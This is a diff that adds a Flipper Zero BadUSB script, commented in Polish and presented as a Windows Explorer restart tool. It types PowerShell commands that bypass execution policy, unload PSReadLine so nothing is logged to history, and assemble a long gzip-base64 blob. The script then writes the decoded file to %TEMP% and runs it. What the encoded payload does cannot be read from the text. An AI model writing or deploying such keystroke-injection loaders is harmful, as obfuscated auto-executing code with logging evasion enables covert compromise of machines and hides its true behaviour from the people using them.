@@ -1,0 +1,81 @@
+REM Restart Eksploratora Windows - Flipper Zero BadUSB
+REM Wygenerowano z win_explorer.ps1 (2026-12-16)
+REM Wymaga: Windows 10/11, uklad klawiatury Polski (programisty) albo US
+DELAY 1000
+GUI r
+DELAY 1000
+STRING powershell -NoProfile -NoExit -ExecutionPolicy Bypass
+ENTER
+DELAY 3000
+STRING Remove-Module PSReadLine -ErrorAction SilentlyContinue; $b=''
+ENTER
+DELAY 500
+STRING $b+='H4sIAAAAAAACA61XbW/bNhD+rl9xaIXZXiwt2VZgcJFijpNm2fKGuEWxtUVBS7TNSCJViZoqp/7v'
+ENTER
+STRING $b+='uyNlWXLcbdhaoIkikffy3HPPkU/h+Gv+c54ClEJ+4J/SWGU889P8CDzIeK5ZpuEsyuk90/gf3ggZ'
+ENTER
+STRING $b+='qjIHASqcFfjIYFbM6YuIlByRKYAVS6qIQWOPf+JDKPJis9isRROJkILpIoO+CJQMWLDEdXpZJDPz'
+ENTER
+STRING $b+='PBhacyrMS8FXDPJI3bNsxXGXNdEX/McCjegB2s+KYMkS/NQKGFIlVSkFr03VORX3HBIuC5iaDAWU'
+ENTER
+STRING $b+='Vb4qIlEyXOrT0luVsAUDyTAZdJ6vlKwgZTmP8EXI5LC7fxVzYPFMQVrkmpvgKmPnWnA0bmwVacYo'
+ENTER
+STRING $b+='FAkspMxzbTH10RkaxS0BpVbUSOWluoc0FpGx86qKI1wlWSRgPJ1cXIyaUtyqkmfTJY9jeOYfQbCq'
+ENTER
+STRING $b+='NDMbBcz4Ck5uruAercP4enpBtr4ud9yzLFPZONBCyduMz3nGZcDhGHoTJbWQBe857m2mFgh93l0w'
+ENTER
+STRING $b+='FTGXOq62Cx2dVfAA7i8q1/7rC/+OlfjTJvpK6Nhsu9vDyx6sIWA6WMLD2nmTCc09sgG942PYtx5L'
+ENTER
+STRING $b+='1qItQtID7yVydZGpQoYThevgzRLNdIzd6BINcVCRZF1zBLcqYYXLmOFMEmGlNX/e5gyWT9BrYlUk'
+ENTER
+STRING $b+='YuwQ/ITu/D3Of8dyqtIx/PKmMecpeFOOXRLm8IPjuHmQiVSPZjEPKwTl0HFNy5yKDP/6VQnp3TK9'
+ENTER
+STRING $b+='BJfLP0eXN5Px5fj29nT8agy9KxFkKldz/a4m0Luzuk8R/3khTSXht0xF/bdIUSEX791rtirZEN5a'
+ENTER
+STRING $b+='r7NYBdF79yRW0QAeHIA2Rr3u30+8F2C3P3mc5KRiEpfbon8DxuK2kA41bNvUyeX4dFRbQ31y++4H'
+ENTER
+STRING $b+='/+xTwFOK2L9CfrEFH+zxc8dDY6yD2sEBvls7623OU61SbwOG8X/OtYfcDdA0eNcs4Y2mgdfiPewy'
+ENTER
+STRING $b+='GT5bY81ejAg5/7d70F2n2lcijkVel/ynw8N2pBTXhOr9Eo3kJlR3joX/uW++LEUcXmiegHeJ6GUs'
+ENTER
+STRING $b+='tlxoGOLRtn8VFHw2wGEdlti33s3sngeaOvSDb+DwkPcceo18f+uHM2QzYr6zYqvqdsl6QDGrOPwn'
+ENTER
+STRING $b+='ul6gaZMqbcM9Yg79V9jRdkM3QTQ3oODmcHBsMNoDArmsM18b2BBXx7Vy2QDYQDtw3EytcKhQW/Xr'
+ENTER
+STRING $b+='ZZ/hirO82OJxyeWCgpkWycDHH45D7QO9P8wcpI7vahXV62mj36nCQTAXkLPEDjGViGDvEEPShzHT'
+ENTER
+STRING $b+='fKHsjKBXtYwlG0lJMzUzVGpxeadF7YQ2AlX1KH0b7cm+0WyDddGdJJl5Di5pnFEcyuG3xudoJ2Kb'
+ENTER
+STRING $b+='U4l6GJjMcEZKUkiG6oFSiW8NmGgFvXIEHOEVICQc+f6Pg7r7287aC+e08FGtNrs2inLHE/Un30eC'
+ENTER
+STRING $b+='uf+yiGPLz31dgOA9t0kfHGwFyYZDb4wb+5P46Eml7Uei3wyjjOqvu2VYd0vRp1qQGyyFqofICB4O'
+ENTER
+STRING $b+='19B/OBpd4++rkwH209wGM8TUN3T8Do7w26DuiMZ5Wy9NnWu4ZRUsRzWeXjOnNmc4ybFi9eEoQFJF'
+ENTER
+STRING $b+='KkkLwuvJlyaTUc6aODf2fMaJjs0RbfeAVhNJ8McNP63wzJTcKQSxZ59/+P7dZiMdHjd9b3D+YvcL'
+ENTER
+STRING $b+='PthBgNDFoEJ85qmk9kmxt+5Z0nuOySK7pSnINyYsL1/iwH3UKQul8XzVapPXm3Pm/r7eO7GPOgn8'
+ENTER
+STRING $b+='16li0rP2N9vbR2yrZ7FISKrIxylKxcAfh2EdRv/oGfGlXJL6/99YwGMybPlBodfG+zbIfYPs2eGh'
+ENTER
+STRING $b+='ifMroaGXGXKx15YeKgvJTozlruUUiziCic7ig+lSzPXBWR7AC3hdf0RZ4vaAhjtfNN57u81KbAhX'
+ENTER
+STRING $b+='gsWsxYar5hYw7FwihhBgtFmRIOVKwULkHZd1D8hm0HTzNmbIIAoGzwQdk8nxEKYc23LZfh6nKT7S'
+ENTER
+STRING $b+='mb+79h8gawPvSn+CXa339kxgYLTZfqltthNse/XCexWJfZqtKjzlmrarcKqtqkAUNvX/djLalbX6'
+ENTER
+STRING $b+='HkfShaV1+31jGW2d4Th4fExZk1uFlKy/eK+l+GhIfI9SBL0h9AZPqKjdk6xR1s5J2+Mf4XAXMbxj'
+ENTER
+STRING $b+='nBuV6M7AdpDVsH3zbWS32n/zOM84J4x5nPMdTUdff9irIp4JYAUUFiJPGHQiHaDl/Sdh6F6QLuiq'
+ENTER
+STRING $b+='2hr4FSRqQSN9hXfHYFmSVsQsNBM7p9ZSMVLjHkmxqT7mQvdpm58KqZ/YvivNKcui84xVjvPlwXw7'
+ENTER
+STRING $b+='nagkQWWx+v5vyPEX6oohig0RAAA='
+ENTER
+REM Dekodowanie do %TEMP%, weryfikacja sumy kontrolnej i uruchomienie
+STRING $f="$env:TEMP\win_explorer.ps1"; $g=[IO.Compression.GZipStream]::new([IO.MemoryStream]::new(
+STRING [Convert]::FromBase64String($b)),[IO.Compression.CompressionMode]::Decompress); 
+STRING $o=[IO.File]::Create($f); $g.CopyTo($o); $o.Close(); 
+STRING if((Get-FileHash $f).Hash -eq '08cb25bc69038f7766901e4e15a78be839294e04fdb43de78c843467ac8775e2'){cls; & $f}
+STRING else{'BLAD: plik uszkodzony przy wpisywaniu - uruchom ponownie'}
+ENTER
